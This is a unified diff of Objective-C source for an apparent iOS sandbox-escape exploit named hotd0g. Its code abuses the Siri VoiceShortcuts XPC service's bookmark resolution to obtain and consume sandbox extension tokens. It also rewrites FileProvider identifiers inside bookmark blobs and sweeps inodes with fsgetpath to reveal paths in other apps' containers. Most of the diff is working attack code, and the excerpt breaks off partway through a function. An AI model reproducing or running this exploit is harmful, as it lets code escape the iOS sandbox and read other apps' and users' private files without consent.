@@ -1,3 +1,28 @@
+//
+//  Hotd0gShim.m
+//  hotd0g
+//
+//  Created by Simon Münch on 7/24/26.
+//
+
+/*
+     hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
+     Copyright (C) 2026 Simon Münch (lostfnm)
+
+     This program is free software: you can redistribute it and/or modify
+     it under the terms of the GNU General Public License as published by
+     the Free Software Foundation, either version 3 of the License, or
+     (at your option) any later version.
+
+     This program is distributed in the hope that it will be useful,
+     but WITHOUT ANY WARRANTY; without even the implied warranty of
+     MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+     GNU General Public License for more details.
+
+     You should have received a copy of the GNU General Public License
+     along with this program.  If not, see <https://www.gnu.org/licenses/>.
+*/
+
 #import "Hotd0gShim.h"
 #import <FileProvider/FileProvider.h>
 #import <dlfcn.h>
@@ -8,37 +33,49 @@
 #import <fcntl.h>
 #import <sys/utsname.h>
 #import <sys/sysctl.h>
-#import <sys/syscall.h>
-#import <sys/mount.h>
-
-#ifndef SYS_fsgetpath
-#define SYS_fsgetpath 557
-#endif
 
 extern int64_t sandbox_extension_consume(const char *token);
 extern int sandbox_extension_release(int64_t handle);
 
 @class FPSandboxingURLWrapper;
 
+/// resolveBookmarkData: replies with THREE args (wrapper, bookmark, error). Matching the
+/// exact signature matters — a bare (id) reply yields a misleading 4097/INTERRUPTED error.
 @protocol HDVoiceShortcuts <NSObject>
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
 @end
 
+@protocol HDFileProviderDaemon <NSObject>
+- (void)getDomainsForProviderIdentifier:(NSString *)provider
+                      completionHandler:(void (^)(NSString *providerIdentifier, NSArray *domains, NSError *error))completion;
+- (void)addDomain:(id)domain forProviderIdentifier:(NSString *)provider
+        byImportingDirectoryAtURL:(NSURL *)url nonWrappedURL:(NSURL *)nonWrappedURL
+        userAllowedDBDrop:(BOOL)allowed knownFolders:(NSArray *)knownFolders
+        completionHandler:(void (^)(NSString *domainIdentifier, NSError *error))completion;
+- (void)removeDomain:(id)domain completionHandler:(void (^)(NSError *error))completion;
+- (void)extendSandboxForFileURL:(NSURL *)url fromProviderID:(NSString *)provider
+    toConsumerID:(NSString *)consumer completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, NSError *error))completion;
+- (void)extendBookmarkForFileURL:(NSURL *)url toConsumerID:(NSString *)consumer
+    options:(NSUInteger)options completionHandler:(void (^)(NSData *bookmark, NSError *error))completion;
+- (void)extendBookmarkForItemID:(id)itemID consumerID:(NSString *)consumer
+    completionHandler:(void (^)(NSString *bookmarkableString, NSError *error))completion;
+- (void)documentURLFromItemID:(id)itemID creatingPlaceholderIfMissing:(BOOL)create
+    ignoreAlternateContentsURL:(BOOL)ignore
+    completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, FPSandboxingURLWrapper *alternate, NSError *error))completion;
+@end
+
+#pragma mark - logging
+
 static void (^gLog)(NSString *) = nil;
 static id gConn = nil;
 static id<HDVoiceShortcuts> gProxy = nil;
-static NSArray<NSDictionary *> *gSweep = nil;
-static NSDictionary<NSString *, NSNumber *> *gInoOf = nil;
 
-void hd_set_logger(void (^log)(NSString *line)) {
-    gLog = [log copy];
-}
+void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
 
 static void L(NSString *fmt, ...) {
-    va_list ap;
-    va_start(ap, fmt);
+    va_list ap; va_start(ap, fmt);
     NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
     va_end(ap);
     fprintf(stdout, "[hotd0g] %s\n", line.UTF8String ?: "(null)");
@@ -50,6 +87,8 @@ static void L(NSString *fmt, ...) {
 static NSString *NormalizedPrivatePath(NSString *path) {
     return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : (path ?: @"");
 }
+
+#pragma mark - read-only filesystem primitives
 
 static NSString *ModeString(mode_t m) {
     char s[11];
@@ -72,6 +111,7 @@ static NSString *ModeString(mode_t m) {
     return @(s);
 }
 
+/// Counts entries without keeping them. -1 means opendir failed; errno is left set.
 static int CountEntries(const char *p) {
     DIR *d = opendir(p);
     if (!d) return -1;
@@ -85,13 +125,12 @@ static int CountEntries(const char *p) {
     return n;
 }
 
+/// Used by hd_status; `count` adds the opendir walk.
 static NSDictionary *StatusCommon(NSString *path, BOOL count) {
     const char *p = path.fileSystemRepresentation;
-    if (!p) {
-        return @{ @"exists": @NO, @"errnoValue": @(EINVAL), @"isDir": @NO,
-                  @"readable": @NO, @"writable": @NO, @"listable": @NO,
-                  @"entryCount": @(-1) };
-    }
+    if (!p) return @{ @"exists": @NO, @"errnoValue": @(EINVAL), @"isDir": @NO,
+                      @"readable": @NO, @"writable": @NO, @"listable": @NO,
+                      @"entryCount": @(-1) };
     struct stat st;
     BOOL exists = (lstat(p, &st) == 0);
     int le = exists ? 0 : errno;
@@ -104,7 +143,7 @@ static NSDictionary *StatusCommon(NSString *path, BOOL count) {
         }
     }
     BOOL readable = (access(p, R_OK) == 0);
-    BOOL writable = (access(p, W_OK) == 0);
+    BOOL writable = (access(p, W_OK) == 0);   // permission query only; writes nothing
     int n = count && isDir ? CountEntries(p) : -1;
     return @{ @"exists": @(exists), @"errnoValue": @(le), @"isDir": @(isDir),
               @"readable": @(readable), @"writable": @(writable),
@@ -117,9 +156,7 @@ static NSDictionary *StatusCommon(NSString *path, BOOL count) {
               @"mtime": @(exists ? (double)st.st_mtimespec.tv_sec : 0) };
 }
 
-NSDictionary *hd_status(NSString *path) {
-    return StatusCommon(path, YES);
-}
+NSDictionary *hd_status(NSString *path) { return StatusCommon(path, YES); }
 
 NSDictionary *hd_list(NSString *path) {
     const char *p = path.fileSystemRepresentation;
@@ -159,10 +196,7 @@ NSDictionary *hd_list(NSString *path) {
         if (isLink) {
             char buf[PATH_MAX];
             ssize_t n = readlink(fp, buf, sizeof(buf) - 1);
-            if (n > 0) {
-                buf[n] = 0;
-                linkTarget = @(buf);
-            }
+            if (n > 0) { buf[n] = 0; linkTarget = @(buf); }
             struct stat ts;
             if (stat(fp, &ts) == 0) linkIsDir = S_ISDIR(ts.st_mode);
         }
@@ -185,10 +219,9 @@ NSDictionary *hd_list(NSString *path) {
         }];
     }
     closedir(d);
-    if (readError) {
+    if (readError)
         return @{ @"ok": @NO, @"complete": @NO, @"errnoValue": @(readError),
                   @"skippedNames": @(skippedNames), @"entries": out };
-    }
     [out sortUsingComparator:^NSComparisonResult(NSDictionary *a, NSDictionary *b) {
         BOOL da = [a[@"isDir"] boolValue] || [a[@"linkIsDir"] boolValue];
         BOOL db = [b[@"isDir"] boolValue] || [b[@"linkIsDir"] boolValue];
@@ -206,8 +239,7 @@ NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long l
     struct stat st;
     unsigned long long size = (fstat(fd, &st) == 0) ? (unsigned long long)st.st_size : 0;
     if (offset && lseek(fd, (off_t)offset, SEEK_SET) < 0) {
-        int e = errno;
-        close(fd);
+        int e = errno; close(fd);
         return @{ @"ok": @NO, @"errnoValue": @(e), @"size": @(size) };
     }
     NSMutableData *buf = [NSMutableData dataWithLength:(NSUInteger)maxBytes];
@@ -219,14 +251,27 @@ NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long l
     return @{ @"ok": @YES, @"errnoValue": @0, @"size": @(size), @"data": buf };
 }
 
+#pragma mark - the bug
+
+static NSString *TokenPreview(NSData *token) {
+    NSMutableString *s = [NSMutableString string];
+    const unsigned char *b = token.bytes;
+    for (NSUInteger i = 0; i < MIN(token.length, (NSUInteger)320); i++) {
+        if (b[i] >= 0x20 && b[i] < 0x7f) [s appendFormat:@"%c", b[i]];
+        else [s appendFormat:@"\\x%02x", b[i]];
+    }
+    return s;
+}
+
+/// Reads the issued extension class straight out of the token. read-write is
+/// checked FIRST because "read" is a prefix of "read-write".
 static NSString *TokenClass(NSData *token) {
     NSString *s = [[NSString alloc] initWithData:token encoding:NSASCIIStringEncoding];
     if (!s) {
         NSMutableString *m = [NSMutableString string];
         const unsigned char *b = token.bytes;
-        for (NSUInteger i = 0; i < token.length; i++) {
+        for (NSUInteger i = 0; i < token.length; i++)
             [m appendFormat:@"%c", (b[i] >= 0x20 && b[i] < 0x7f) ? b[i] : '.'];
-        }
         s = m;
     }
     if ([s containsString:@"com.apple.app-sandbox.read-write"]) return @"read-write";
@@ -260,41 +305,44 @@ NSDictionary *hd_connect(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
     NSLock *lock = ConnectLock();
     [lock lock];
+    // Already connected: hand back the live proxy instead of building a second
+    // connection over the globals the first proxy still points at. Two concurrent
+    // connects previously released gConn underneath an in-flight proxy and trapped.
     if (gProxy && gConn) {
         [lock unlock];
-        return @{ @"ok": @YES,
-                  @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
-                  @"control": @"reused",
-                  @"shortcutCount": @(-1) };
+        L(@"hd_connect: reusing the live connection");
+        return @{ @"ok": @YES, @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
+                  @"control": @"reused", @"shortcutCount": @(-1) };
     }
     LoadFrameworks();
 
     Class connCls = NSClassFromString(@"NSXPCConnection");
-    if (!connCls) {
-        [lock unlock];
-        return @{ @"ok": @NO, @"error": @"NSXPCConnection absent" };
-    }
+    if (!connCls) { [lock unlock]; return @{ @"ok": @NO, @"error": @"NSXPCConnection absent" }; }
     gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
                                   withObject:@"com.apple.siri.VoiceShortcuts.xpc"
                                   withObject:nil];
-    if (!gConn) {
-        [lock unlock];
-        return @{ @"ok": @NO, @"error": @"could not create NSXPCConnection" };
-    }
+    if (!gConn) { [lock unlock]; return @{ @"ok": @NO, @"error": @"could not create NSXPCConnection" }; }
 
+    // Build the interface from the daemon's REAL protocol so the wire signature
+    // cannot be mine to get wrong; fall back to the local declaration only if the
+    // framework did not load.
     Protocol *real = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
     NSXPCInterface *iface = real
         ? [NSXPCInterface interfaceWithProtocol:real]
         : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
+    L(real ? @"interface built from REAL VCVoiceShortcutManagerXPCInterface"
+           : @"WARNING: real protocol absent, using local declaration");
     [gConn setRemoteObjectInterface:iface];
     [gConn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); }];
     [gConn setInvalidationHandler:^{ L(@"!! INVALIDATED"); }];
     [gConn resume];
+    L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
 
     gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
         L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
     }];
 
+    // Harness control first. If this does not reply, nothing below it means anything.
     __block NSNumber *count = nil;
     __block NSString *cerr = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
@@ -305,84 +353,88 @@ NSDictionary *hd_connect(void) {
     }];
     BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
     if (timedOut) {
+        L(@"CONTROL getVoiceShortcuts -> NO REPLY within 8s");
         [lock unlock];
-        return @{ @"ok": @NO,
-                  @"protocolReal": @(real != nil),
+        return @{ @"ok": @NO, @"protocolReal": @(real != nil),
                   @"control": @"no reply within 8s",
                   @"error": @"harness control did not reply" };
     }
+    L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
     [lock unlock];
-    return @{ @"ok": @YES,
-              @"protocolReal": @(real != nil),
+    return @{ @"ok": @YES, @"protocolReal": @(real != nil),
               @"control": count ? [NSString stringWithFormat:@"%@ shortcuts", count] : (cerr ?: @"replied"),
               @"shortcutCount": count ?: @(-1) };
-}
-
-static int64_t ConsumeScope(NSData *scope) {
-    if (!scope.length) return -1;
-    NSMutableData *z = [scope mutableCopy];
-    char nul = 0;
-    [z appendBytes:&nul length:1];
-    return sandbox_extension_consume((const char *)z.bytes);
-}
-
-static NSData *BookmarkFor(NSString *path, NSString **outErr) {
-    NSError *e = nil;
-    NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
-                                       includingResourceValuesForKeys:nil
-                                                        relativeToURL:nil error:&e];
-    if (!bm.length && outErr) {
-        *outErr = [NSString stringWithFormat:@"%@ %ld", e.domain, (long)e.code];
-    }
-    return bm;
 }
 
 NSDictionary *hd_grant(NSString *path) {
     if (!gProxy) {
         NSDictionary *c = hd_connect();
-        if (![c[@"ok"] boolValue]) {
+        if (![c[@"ok"] boolValue])
             return @{ @"ok": @NO, @"stage": @"connect", @"tokenClass": @"none",
                       @"tokenBytes": @0, @"handle": @(-1),
                       @"error": c[@"error"] ?: @"connect failed" };
-        }
     }
+
     NSDictionary *before = hd_status(path);
+    L(@"grant %@", path);
+    L(@"  BEFORE exists=%@ readable=%@ writable=%@ listable=%@ entries=%@ errno=%@",
+      before[@"exists"], before[@"readable"], before[@"writable"],
+      before[@"listable"], before[@"entryCount"], before[@"errnoValue"]);
+
+    // bookmarkDataWithOptions: fails (NSCocoaError 260) for a path that cannot be
+    // lstat'd, so such a path cannot be probed this way at all. errno=2 in the
+    // pre-state means UNTESTED, not denied.
     if (![before[@"exists"] boolValue]) {
+        L(@"  cannot lstat (errno=%@) -> UNTESTED, bookmark cannot be built", before[@"errnoValue"]);
         return @{ @"ok": @NO, @"stage": @"lstat", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": @"lstat failed" };
+                  @"error": [NSString stringWithFormat:@"lstat failed, errno=%@ — UNTESTED, not denied",
+                             before[@"errnoValue"]] };
     }
-    NSString *bmErr = nil;
-    NSData *bm = BookmarkFor(path, &bmErr);
+
+    NSError *bmErr = nil;
+    NSURL *target = [NSURL fileURLWithPath:path];
+    NSData *bm = [target bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil
+                                   relativeToURL:nil error:&bmErr];
     if (!bm.length) {
+        L(@"  bookmarkDataWithOptions failed: %@ %ld", bmErr.domain, (long)bmErr.code);
         return @{ @"ok": @NO, @"stage": @"bookmark", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": bmErr ?: @"bookmark failed" };
+                  @"error": [NSString stringWithFormat:@"%@ %ld — UNTESTED, not denied",
+                             bmErr.domain, (long)bmErr.code] };
     }
+    L(@"  bookmark built: %lu B", (unsigned long)bm.length);
 
     __block NSData *scope = nil;
     __block NSString *resolved = nil;
     __block NSString *xerr = nil;
+    __block NSString *wrapperClass = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
     [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *bookmark, NSError *error) {
         id wo = (id)w;
         if (wo) {
+            wrapperClass = NSStringFromClass([wo class]);
             @try {
                 scope = [wo valueForKey:@"scope"];
                 resolved = [[wo valueForKey:@"url"] path];
             } @catch (NSException *ex) {
-                xerr = ex.reason;
+                xerr = [NSString stringWithFormat:@"KVC on wrapper: %@", ex.reason];
             }
         }
         if (error) xerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
         dispatch_semaphore_signal(sem);
     }];
     if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0) {
+        L(@"  resolveBookmarkData -> NO REPLY within 8s");
         return @{ @"ok": @NO, @"stage": @"timeout", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
                   @"error": @"no reply within 8s" };
     }
+    L(@"  resolveBookmarkData -> wrapper=%@ url=%@ scope=%luB error=%@",
+      wrapperClass ?: @"nil", resolved ?: @"nil", (unsigned long)scope.length, xerr ?: @"none");
+
     if (!scope.length) {
+        // Only NSPOSIXErrorDomain 1 back from the daemon is a real denial.
         return @{ @"ok": @NO, @"stage": @"no-token", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before,
                   @"after": hd_status(path),
@@ -390,14 +442,30 @@ NSDictionary *hd_grant(NSString *path) {
                   @"error": xerr ?: @"no scope token in reply" };
     }
 
-    int64_t handle = ConsumeScope(scope);
+    NSString *cls = TokenClass(scope);
+    NSMutableData *z = [scope mutableCopy];
+    char nul = 0;
+    [z appendBytes:&nul length:1];
+    int64_t handle = sandbox_extension_consume((const char *)z.bytes);
+    L(@"  token class=%@ (%lu B), sandbox_extension_consume -> %lld", cls, (unsigned long)scope.length, handle);
+
     NSDictionary *after = hd_status(path);
+    L(@"  AFTER  readable=%@ writable=%@ listable=%@ entries=%@",
+      after[@"readable"], after[@"writable"], after[@"listable"], after[@"entryCount"]);
+
+    BOOL gainedRead = (![before[@"listable"] boolValue] && [after[@"listable"] boolValue]) ||
+                      (![before[@"readable"] boolValue] && [after[@"readable"] boolValue]);
+    L(@"  >>> %@", gainedRead ? @"NEW ACCESS (was denied before the grant)"
+                              : @"already accessible before the grant — not a new win");
+
     return @{ @"ok": @(handle > 0 || [after[@"listable"] boolValue] || [after[@"readable"] boolValue]),
               @"stage": @"done",
               @"resolvedPath": resolved ?: path,
-              @"tokenClass": TokenClass(scope),
+              @"tokenClass": cls,
               @"tokenBytes": @(scope.length),
               @"handle": @(handle),
+              @"gainedAccess": @(gainedRead),
+              @"tokenPreview": TokenPreview(scope),
               @"before": before,
               @"after": after };
 }
@@ -424,6 +492,62 @@ NSDictionary *hd_identity(void) {
     };
 }
 
+#pragma mark - synchronous bookmark resolution
+
+/// One synchronous resolveBookmarkData: round trip against the live proxy.
+static BOOL ResolveOnceTimeoutOnProxy(id proxy, NSData *bm, NSString **outURL, NSData **outScope,
+                                       NSString **outErr, NSTimeInterval timeout) {
+    if (!proxy) { if (outErr) *outErr = @"no proxy"; return NO; }
+    __block NSString *url = nil, *err = nil;
+    __block NSData *scope = nil;
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    [proxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
+        id wo = (id)w;
+        if (wo) {
+            @try {
+                scope = [wo valueForKey:@"scope"];
+                url = [[wo valueForKey:@"url"] path];
+            } @catch (NSException *ex) { err = ex.reason; }
+        }
+        if (e) err = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code,
+                      e.localizedDescription ?: @""];
+        dispatch_semaphore_signal(sem);
+    }];
+    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
+        if (outErr) *outErr = [NSString stringWithFormat:@"no reply within %.2fs", timeout];
+        return NO;
+    }
+    if (outURL) *outURL = url;
+    if (outScope) *outScope = scope;
+    if (outErr) *outErr = err;
+    return scope.length > 0;
+}
+
+static BOOL ResolveOnceTimeout(NSData *bm, NSString **outURL, NSData **outScope,
+                               NSString **outErr, NSTimeInterval timeout) {
+    return ResolveOnceTimeoutOnProxy(gProxy, bm, outURL, outScope, outErr, timeout);
+}
+
+static int64_t ConsumeScope(NSData *scope) {
+    if (!scope.length) return -1;
+    NSMutableData *z = [scope mutableCopy];
+    char nul = 0; [z appendBytes:&nul length:1];
+    return sandbox_extension_consume((const char *)z.bytes);
+}
+
+static NSData *BookmarkFor(NSString *path, NSString **outErr) {
+    NSError *e = nil;
+    NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
+                                       includingResourceValuesForKeys:nil
+                                                        relativeToURL:nil error:&e];
+    if (!bm.length && outErr)
+        *outErr = [NSString stringWithFormat:@"%@ %ld", e.domain, (long)e.code];
+    return bm;
+}
+
+#pragma mark - bookmark blob structure
+
 static uint32_t BMRead32(NSData *d, NSUInteger off, BOOL *ok) {
     if (off + 4 > d.length) { *ok = NO; return 0; }
     uint32_t v = 0;
@@ -431,6 +555,9 @@ static uint32_t BMRead32(NSData *d, NSUInteger off, BOOL *ok) {
     return OSSwapLittleToHostInt32(v);
 }
 
+#pragma mark - bookmark record lookup
+
+/// Record offset for a TOC key, or UINT32_MAX. Walks the whole TOC chain.
 static uint32_t BMKeyOffset(NSData *bm, NSUInteger hdr, uint32_t key) {
     BOOL ok = YES;
     uint32_t tocOff = BMRead32(bm, hdr, &ok);
@@ -452,6 +579,16 @@ static uint32_t BMKeyOffset(NSData *bm, NSUInteger hdr, uint32_t key) {
     return UINT32_MAX;
 }
 
+#pragma mark - bookmark serializer
+
+/// Re-serializes a bookmark, preserving its header and TOC chain. Array records (0x0601)
+/// hold child offsets, so children are emitted first and the offsets rewritten.
+static uint32_t BMEmit(NSData *src, NSUInteger hdr, uint32_t oldOff,
+                       NSMutableData *body, NSMutableDictionary *memo,
+                       uint32_t leafOldOff, NSData *leafReplacement,
+                       uint32_t leafType, BOOL *bad);
+
+/// Appends one record and returns its new offset (relative to hdr).
 static uint32_t BMAppend(NSMutableData *body, uint32_t type, const void *data, uint32_t len) {
     while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
     uint32_t off = (uint32_t)body.length;
@@ -468,6 +605,8 @@ static uint32_t BMEmit(NSData *src, NSUInteger hdr, uint32_t oldOff,
                        uint32_t leafOldOff, NSData *leafReplacement,
                        uint32_t leafType, BOOL *bad) {
     if (*bad) return 0;
+    // The leaf is emitted fresh, at its new length, and must not be memoised
+    // against the old offset in case the same string record is shared.
     if (oldOff == leafOldOff && leafReplacement) {
         return BMAppend(body, leafType, leafReplacement.bytes, (uint32_t)leafReplacement.length);
     }
@@ -503,6 +642,9 @@ static uint32_t BMEmit(NSData *src, NSUInteger hdr, uint32_t oldOff,
     return newOff;
 }
 
+#pragma mark - the FileProvider item identifier (bookmark key 0x2070)
+
+/// Raw bytes of the record a TOC key points at, with its type. Nil when the key is absent.
 static NSData *BMRecordFor(NSData *bm, uint32_t key, uint32_t *outType) {
     BOOL ok = YES;
     uint32_t hdr = BMRead32(bm, 12, &ok);
@@ -516,6 +658,8 @@ static NSData *BMRecordFor(NSData *bm, uint32_t key, uint32_t *outType) {
     if (outType) *outType = type;
     return [bm subdataWithRange:NSMakeRange(base + 8, len)];
 }
+
+/// Full rebuild replacing ONE TOC key's record wholesale (any length/type), or dropping it.
 
 static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
                               uint32_t newType, BOOL drop, NSString **err) {
@@ -606,34 +750,76 @@ static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
     return outBM;
 }
 
+/// Resolve and report which URL came back - the whole point of the swap tests is WHICH
+/// path the daemon hands back, not merely whether it succeeded.
+
+/// Swap one `fp:` identifier's item component, keeping everything else - including the
+/// 32-byte base64 prefix - byte for byte.
+
 static NSString *FPIDMake(NSString *blob, NSString *provider, NSString *domain, NSString *item) {
     return [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, provider, domain, item];
 }
 
+#pragma mark - fsgetpath
+
+#include <sys/syscall.h>
+#include <sys/mount.h>
+
+#ifndef SYS_fsgetpath
+#define SYS_fsgetpath 557
+#endif
+
+/// fsgetpath(buf, buflen, fsid*, objid) -> length, or -1/errno.
 static long FsGetPath(char *buf, size_t len, fsid_t fsid, uint64_t objid) {
     return syscall(SYS_fsgetpath, buf, len, &fsid, objid);
 }
 
-static NSArray<NSDictionary *> *SweepSnapshot(void) {
+#pragma mark - inode sweep as a capability
+
+static NSArray<NSDictionary *> *gSweep = nil;
+
+static NSLock *SweepLock(void) {
     static NSLock *lock;
     static dispatch_once_t once;
     dispatch_once(&once, ^{ lock = [NSLock new]; });
-    [lock lock];
-    NSArray<NSDictionary *> *snap = gSweep;
-    [lock unlock];
-    return snap;
+    return lock;
 }
 
-static NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds) {
+static NSArray<NSDictionary *> *SweepSnapshot(void) {
+    NSLock *lock = SweepLock();
+    [lock lock];
+    NSArray<NSDictionary *> *snapshot = gSweep;
+    [lock unlock];
+    return snapshot;
+}
+
+NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds) {
     struct statfs sfs;
-    if (statfs("/private/var/mobile", &sfs) != 0) {
-        return @{ @"tried": @0, @"resolved": @0, @"hidden": @0, @"elapsed": @0, @"paths": @[] };
-    }
+    if (statfs("/private/var/mobile", &sfs) != 0)
+        return @{ @"tried": @0, @"resolved": @0, @"hidden": @0, @"elapsed": @0,
+                  @"categories": @[], @"paths": @[] };
     fsid_t fsid = sfs.f_fsid;
+    NSString *ourContainer = [[[NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES) firstObject]
+        stringByDeletingLastPathComponent] copy];
+
     NSMutableArray<NSDictionary *> *paths = [NSMutableArray array];
     NSDate *t0 = [NSDate date];
     unsigned long long tried = 0, resolved = 0, hidden = 0;
     char buf[PATH_MAX];
+
+    // name -> @[total, hidden, NSMutableArray samples]
+    NSMutableDictionary *cats = [NSMutableDictionary dictionary];
+    void (^bump)(NSString *, BOOL, NSString *) = ^(NSString *cat, BOOL isHidden, NSString *p) {
+        NSMutableArray *c = cats[cat];
+        if (!c) { c = [NSMutableArray arrayWithObjects:@0, @0, [NSMutableArray array], nil]; cats[cat] = c; }
+        c[0] = @([c[0] unsignedLongLongValue] + 1);
+        if (isHidden) {
+            c[1] = @([c[1] unsignedLongLongValue] + 1);
+            NSMutableArray *samples = c[2];
+            if (samples.count < 8) [samples addObject:p];
+        }
+    };
 
     for (unsigned long long ino = 1; ino <= maxInodes; ino++) {
         if (-[t0 timeIntervalSinceNow] > seconds) break;
@@ -645,24 +831,55 @@ static NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds
         struct stat st;
         BOOL accessible = (lstat(p.fileSystemRepresentation, &st) == 0);
         if (!accessible) hidden++;
+
+        NSString *cat;
+        if (ourContainer.length && [p hasPrefix:ourContainer]) {
+            cat = @"our own container";
+        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/Application/"]) {
+            cat = @"other apps' data containers";
+        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Shared/AppGroup/"]) {
+            cat = @"app groups";
+        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/PluginKitPlugin/"]) {
+            cat = @"app extensions";
+        } else if ([p hasPrefix:@"/private/var/mobile/Library/"]) {
+            cat = @"user Library";
+        } else if ([p hasPrefix:@"/private/var/mobile/Media/"]) {
+            cat = @"user Media";
+        } else {
+            cat = @"other";
+        }
+        bump(cat, !accessible, p);
+
         [paths addObject:@{ @"ino": @(ino), @"path": p, @"accessible": @(accessible) }];
     }
 
-    static NSLock *lock;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ lock = [NSLock new]; });
+    NSMutableArray *catsOut = [NSMutableArray array];
+    for (NSString *k in [cats.allKeys sortedArrayUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
+        return [cats[b][0] compare:cats[a][0]];
+    }]) {
+        NSArray *c = cats[k];
+        [catsOut addObject:@{ @"name": k, @"total": c[0], @"hidden": c[1], @"samples": c[2] }];
+    }
+
+    double el = -[t0 timeIntervalSinceNow];
+    L(@"inode sweep: %llu tried, %llu resolved, %llu hidden, %.2fs", tried, resolved, hidden, el);
+    for (NSDictionary *c in catsOut)
+        L(@"   %-32s total %@  hidden %@", [c[@"name"] UTF8String], c[@"total"], c[@"hidden"]);
+
     NSArray<NSDictionary *> *completed = [paths copy];
+    NSLock *lock = SweepLock();
     [lock lock];
     gSweep = completed;
     [lock unlock];
 
     return @{ @"tried": @(tried), @"resolved": @(resolved), @"hidden": @(hidden),
-              @"elapsed": @(-[t0 timeIntervalSinceNow]), @"paths": completed };
+              @"elapsed": @(el), @"categories": catsOut, @"paths": completed };
 }
 
+/// A carrier bookmark plus the two identifier components we must reuse verbatim: the
+/// prefix (ignored by the daemon but structurally required) and a REAL domain UUID.
 static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) {
-    static NSData *bm;
-    static NSString *blob, *dom;
+    static NSData *bm; static NSString *blob, *dom;
     static dispatch_once_t once;
     dispatch_once(&once, ^{
         hd_grant(@"/private/var/mobile/Library/Mobile Documents");
@@ -671,11 +888,7 @@ static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) 
         NSData *rec = BMRecordFor(b, 0x2070, NULL);
         NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
         NSArray *p = [fpid componentsSeparatedByString:@"/"];
-        if (p.count >= 4) {
-            bm = b;
-            blob = p[1];
-            dom = p[3];
-        }
+        if (p.count >= 4) { bm = b; blob = p[1]; dom = p[3]; }
     });
     if (!bm) return NO;
     if (outBM) *outBM = bm;
@@ -684,68 +897,62 @@ static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) 
     return YES;
 }
 
-static BOOL ResolveOnceTimeout(NSData *bm, NSString **outURL, NSData **outScope,
-                               NSString **outErr, NSTimeInterval timeout) {
-    if (!gProxy) {
-        if (outErr) *outErr = @"no proxy";
-        return NO;
-    }
-    __block NSString *url = nil, *err = nil;
-    __block NSData *scope = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
-        id wo = (id)w;
-        if (wo) {
-            @try {
-                scope = [wo valueForKey:@"scope"];
-                url = [[wo valueForKey:@"url"] path];
-            } @catch (NSException *ex) {
-                err = ex.reason;
-            }
-        }
-        if (e) {
